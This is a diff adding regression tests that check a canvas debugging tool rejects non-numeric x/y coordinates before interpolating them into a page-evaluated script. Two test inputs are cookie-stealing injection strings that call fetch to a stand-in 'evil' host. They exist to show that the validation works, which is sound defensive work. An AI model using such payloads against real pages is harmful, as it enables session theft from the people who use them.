@@ -1,5 +1,6 @@
 import { describe, expect, it, vi } from 'vitest';
 import { CanvasToolHandlers } from '@server/domains/canvas/handlers';
+import { handlePick } from '@server/domains/canvas/handlers/pick';
 import { fingerprintCanvas, resolveAdapter } from '@server/domains/canvas/handlers/shared';
 import type {
   CanvasDomainDependencies,
@@ -348,6 +349,52 @@ describe('CanvasToolHandlers', () => {
       const result = await handlers.handlePick({ x: 100, y: 200, highlight: true });
       expect(result).toBeDefined();
     });
+
+    // Regression: x/y are interpolated bare into a page.evaluate script string.
+    // The exported `handlePick` can be called with raw args that never passed
+    // `handlers.impl.ts`'s argNumber coercion, so the boundary check must live
+    // in `handlePick` itself and reject before the page ever sees a script.
+    it.each([
+      ['string', '0); fetch("//evil/"+document.cookie); //'],
+      ['NaN', Number.NaN],
+      ['Infinity', Number.POSITIVE_INFINITY],
+      ['-Infinity', Number.NEGATIVE_INFINITY],
+      ['null', null],
+      ['undefined', undefined],
+      ['boolean', true],
+      ['object', {}],
+      ['array', [1]],
+    ])('handlePick rejects non-finite %s x/y before any evaluate call', async (_label, bad) => {
+      const pageController = createSequentialMockPageController(
+        { screen: { x: 0, y: 0 }, canvasX: 0, canvasY: 0 },
+        [],
+      );
+
+      await expect(
+        handlePick(pageController as unknown as PageController, { x: bad, y: 10 }),
+      ).rejects.toThrow(/Invalid x: expected a finite number\./);
+      await expect(
+        handlePick(pageController as unknown as PageController, { x: 10, y: bad }),
+      ).rejects.toThrow(/Invalid y: expected a finite number\./);
+      expect(pageController.evaluate).not.toHaveBeenCalled();
+    });
+
+    it('handlePick still accepts every finite coordinate, including 0, negatives and fractions', async () => {
+      const pageController = createSequentialMockPageController(
+        { screen: { x: 0, y: 0 }, canvasX: 0, canvasY: 0 },
+        [],
+      );
+
+      for (const coords of [
+        { x: 0, y: 0 },
+        { x: -12.5, y: -0.125 },
+        { x: 1920.75, y: 3 },
+      ]) {
+        const result = await handlePick(pageController as unknown as PageController, coords);
+        expect(result.hitTestMethod).toBe('none'); // no engine detected, but not rejected
+      }
+      expect(pageController.evaluate).toHaveBeenCalled();
+    });
   });
 
   // ── handleTraceClick ──────────────────────────────────────────────────
@@ -613,6 +660,40 @@ describe('CanvasToolHandlers', () => {
 
       const eventManager = debuggerManager.getEventManager();
       expect(eventManager.removeEventListenerBreakpoint).toHaveBeenCalledWith('event-bp-1');
+    });
+
+    // x/y are interpolated into the page-evaluated script; a non-number would
+    // otherwise be executed with full page privileges.
+    it.each([
+      ['string', "0); fetch('//evil/'+document.cookie); //"],
+      ['NaN', Number.NaN],
+      ['Infinity', Number.POSITIVE_INFINITY],
+      ['null', null],
+      ['undefined', undefined],
+      ['object', { x: 1 }],
+      ['array', [1]],
+    ])('rejects a non-finite-number x (%s) before evaluating in the page', async (_label, bad) => {
+      const pageController = createMockPageController();
+      const handlers = createHandlers({ pageController });
+
+      await expect(handlers.handleTraceClick({ x: bad, y: 10 })).rejects.toThrow(
+        /Invalid x: expected a finite number/,
+      );
+      expect(pageController.evaluate).not.toHaveBeenCalled();
+    });
+
+    it('still accepts finite non-integer and negative coordinates', async () => {
+      const pageController = createSequentialMockPageController({
+        domEventChain: ['click'],
+        pickedNode: null,
+        engine: 'LayaAir',
+        engineChain: [],
+      });
+      const debuggerManager = createMockDebuggerManager();
+      debuggerManager.waitForPaused.mockResolvedValue({ callFrames: [] });
+      const handlers = createHandlers({ pageController, debuggerManager });
+
+      await expect(handlers.handleTraceClick({ x: -1.5, y: 0.25 })).resolves.toBeDefined();
     });
   });
 });
